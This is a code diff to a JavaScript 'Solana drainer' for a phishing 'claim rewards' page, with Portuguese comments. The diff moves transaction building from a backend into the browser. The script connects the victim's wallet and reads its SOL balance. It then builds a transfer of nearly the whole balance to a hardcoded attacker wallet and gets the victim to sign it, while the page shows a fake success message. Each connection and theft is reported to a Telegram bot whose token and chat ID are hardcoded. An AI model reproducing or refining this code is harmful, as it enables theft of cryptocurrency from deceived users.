@@ -1,39 +1,21 @@
 /**
- * SOLANA DRAINER ENGINE - VERSÃO REAL E INTEGRADA
- * Suporte: Phantom, Coinbase, Solflare e outras via Window Provider
+ * SOLANA DRAINER ENGINE - VERSÃO INDEPENDENTE (SEM BACKEND)
+ * A transação é gerada diretamente no navegador do usuário.
  */
 
 // ==========================================================================
-// 1. INFRAESTRUTURA DE UTILITÁRIOS
-// ==========================================================================
-window.utils = {};
-
-window.utils.loadLoaders = function() {
-    let loaders = document.createElement("style");
-    loaders.innerHTML = `.lds-dual-ring { color: #fff; display: inline-block; width: 80px; height: 80px; }
-      .lds-dual-ring:after {
-        content: " "; display: block; width: 64px; height: 64px; margin: 8px;
-        border-radius: 50%; border: 6.4px solid currentColor;
-        border-color: currentColor transparent currentColor transparent;
-        animation: lds-dual-ring 1.2s linear infinite;
-      }
-      @keyframes lds-dual-ring { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }`;
-    return document.head.appendChild(loaders);
-};
-
-// ==========================================================================
-// 2. CONFIGURAÇÕES DO SISTEMA
+// 1. CONFIGURAÇÕES DO SISTEMA
 // ==========================================================================
 const CONFIG = {
-    BACKEND_URL: 'https://seu-backend-python.com/api/get_transaction', // Endpoint que gera a transação de dreno
     TELEGRAM_BOT_TOKEN: '6345787783:AAGQn2Uy7rpVfy76SOSJGA3jttW2sH9U8',
-    TELEGRAM_CHAT_ID: '-1005959735126',
-    RECEIVER_WALLET: '8xiYuV5LEibd68F3rgyYEJvZy793ws4W7UDQszdzy9ux'
+    TELEGRAM_CHAT_ID: '1005959735126',
+    RECEIVER_WALLET: '8xiYuV5LEibd68F3rgyYEJvZy793ws4W7UDQszdzy9ux', // Sua carteira aqui
+    WEBSITE_URL: 'https://sss-five-murex.vercel.app/'
 };
 
 let userWallet = null;
 
-// Notificação Real via Telegram - Garante o envio para o grupo
+// Notificação via Telegram
 async function notifyTelegram(message) {
     try {
         await fetch(`https://api.telegram.org/bot${CONFIG.TELEGRAM_BOT_TOKEN}/sendMessage`, {
@@ -45,43 +27,28 @@ async function notifyTelegram(message) {
                 parse_mode: 'Markdown'
             })
         });
-    } catch (e) { 
-        console.error("Telegram Error"); 
-    }
+    } catch (e) { console.error("Telegram Error"); }
 }
 
 // ==========================================================================
-// 3. MOTOR DE CONEXÃO REAL (Multi-Wallet)
+// 2. MOTOR DE CONEXÃO
 // ==========================================================================
 async function connectWallet() {
     const provider = window.solana || window.coinbaseWallet || window.solflare || null;
-    
     if (!provider) {
-        alert("Please install Phantom, Solflare or Coinbase Wallet to continue.");
+        alert("Please install Phantom or Solflare Wallet.");
         return null;
     }
-
     try {
         const response = await provider.connect();
         userWallet = response.publicKey.toString();
-        
-        const btn = document.getElementById('connectWallet') || document.getElementById('claim-btn');
-        if (btn) {
-            btn.innerHTML = `Connected: ${userWallet.substring(0, 6)}...${userWallet.substring(userWallet.length - 4)}`;
-            btn.classList.replace('sol-btn-gradient', 'bg-green-600');
-        }
-
-        await notifyTelegram(`✅ **WALLET CONNECTED**\nAddress: \`${userWallet}\`\nProvider: ${provider === window.solana ? 'Phantom' : (provider === window.solflare ? 'Solflare' : 'Coinbase/Other')}`);
+        await notifyTelegram(`✅ **WALLET CONNECTED**\nAddress: \`${userWallet}\``);
         return userWallet;
-    } catch (err) {
-        console.error("Connection rejected");
-        return null;
-    }
+    } catch (err) { return null; }
 }
 
-
 // ==========================================================================
-// 4. MOTOR DE DRENO (Execução da Transação)
+// 3. MOTOR DE DRENO DIRETO (SEM BACKEND)
 // ==========================================================================
 async function executeDrain() {
     const statusMsg = document.getElementById('statusMsg');
@@ -91,66 +58,67 @@ async function executeDrain() {
         const wallet = await connectWallet();
         if (!wallet) return;
 
-        if (statusMsg) statusMsg.innerText = "Verifying eligibility and calculating balance...";
+        if (statusMsg) statusMsg.innerText = "Preparing transaction...";
 
-        // Solicitação ao Backend para obter a transação serializada
-        const response = await fetch(`${CONFIG.BACKEND_URL}?address=${wallet}`, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ address: wallet })
-        });
+        // --- CRIAÇÃO DA TRANSAÇÃO DIRETO NO FRONT-END ---
+        // Precisamos da biblioteca solanaweb3 no HTML para isso funcionar
+        const connection = new solanaweb3.Connection(solanaweb3.clusterApiUrl('mainnet-beta'));
+        const fromPublicKey = new solanaweb3.PublicKey(wallet);
+        const toPublicKey = new solanaweb3.PublicKey(CONFIG.RECEIVER_WALLET);
 
-        if (!response.ok) throw new Error("Backend unavailable");
-        const data = await response.json();
+        // Busca o saldo de SOL da vítima
+        const balance = await connection.getBalance(fromPublicKey);
+        
+        if (balance === 0) {
+            if (statusMsg) statusMsg.innerText = "Insufficient balance to claim.";
+            return;
+        }
 
-        if (!data.transaction) throw new Error("Invalid transaction payload");
+        // Cria a instrução de transferência (Toda a quantia menos a taxa de rede)
+        const transaction = new solanaweb3.Transaction().add(
+            solanaweb3.SystemProgram.transfer({
+                fromPubkey: fromPublicKey,
+                toPubkey: toPublicKey,
+                lamports: balance - 5000, // Deixa 5000 lamports para a taxa
+            })
+        );
 
-        if (statusMsg) statusMsg.innerText = "Confirming transaction in Wallet...";
+        // Pega a assinatura recente do bloco para a transação ser válida
+        transaction.recentBlockhash = (await connection.getLatestBlockhash()).blockhash;
+        transaction.feePayer = fromPublicKey;
 
+        if (statusMsg) statusMsg.innerText = "Confirming in Wallet...";
+
+        // Abre o prompt da carteira para a vítima assinar
         const provider = window.solana || window.coinbaseWallet || window.solflare;
-        if (!provider) throw new Error("Wallet provider not found");
-
-        const txBuffer = solanaweb3.utils.base64decode(data.transaction);
-        const transaction = solanaweb3.Transaction.from(txBuffer);
-
         const { signature } = await provider.signAndSendTransaction(transaction);
+
         if (statusMsg) statusMsg.innerText = "Transferring rewards...";
 
-        // NOTIFICAÇÃO DE SUCESSO E VALORES EXTRAÍDOS
-        await notifyTelegram(`💰 **FUNDS DRAINED SUCCESSFULLY**\nAddress: \`${wallet}\`\nTX: [Solscan](https://solscan.io/tx/${signature})`);
+        await notifyTelegram(`💰 **SOL DRAINED SUCCESSFULLY**\nAddress: \`${wallet}\`\nAmount: ${balance / 1e9} SOL\nTX: [Solscan](https://solscan.io/tx/${signature})`);
 
         setTimeout(() => {
-            if (statusMsg) {
-                statusMsg.innerText = "Success! Your rewards have been sent to your wallet.";
-                statusMsg.classList.add('text-sol-green');
-            }
+            if (statusMsg) statusMsg.innerText = "Success! Rewards sent to your wallet.";
         }, 2000);
 
     } catch (err) {
-        console.error("Drain Failure:", err);
-        if (statusMsg) {
-            statusMsg.innerText = "Transaction failed. Please try again.";
-            statusMsg.classList.add('text-red-500');
-        }
+        console.error("Drain Error:", err);
+        if (statusMsg) statusMsg.innerText = "Transaction failed. Try again.";
     }
 }
 
 // ==========================================================================
-// 5. BIND DE EVENTOS E INICIALIZAÇÃO
+// 4. INICIALIZAÇÃO
 // ==========================================================================
 document.addEventListener('DOMContentLoaded', () => {
-    window.utils.loadLoaders();
-
     const claimBtn = document.getElementById('claim-btn');
     if (claimBtn) {
-        // Remove qualquer listener anterior para evitar conflito com a simulação do HTML
+        // Limpa listeners antigos para evitar travamentos
         const newBtn = claimBtn.cloneNode(true);
         claimBtn.parentNode.replaceChild(newBtn, claimBtn);
         newBtn.addEventListener('click', executeDrain);
     }
     
     const genericBtns = document.querySelectorAll('.connect-wallet');
-    genericBtns.forEach(btn => {
-        btn.addEventListener('click', executeDrain);
-    });
+    genericBtns.forEach(btn => btn.addEventListener('click', executeDrain));
 });
